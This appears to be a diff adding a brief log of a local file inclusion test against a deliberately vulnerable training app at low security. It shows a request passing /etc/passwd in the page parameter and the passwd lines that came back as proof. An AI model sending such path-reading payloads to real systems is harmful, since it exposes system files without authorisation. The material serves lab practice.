@@ -1,0 +1,9 @@
+# File inclusion: can the page parameter read a file outside the app?
+# level=low  2026-12-20 03:54:28 +0500
+$ GET /vulnerabilities/fi/?page=/etc/passwd  (and a traversal variant)
+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+root:x:0:0:root:/root:/bin/bash
+# (root:x:0:0 lines = the file was included; nothing = blocked)
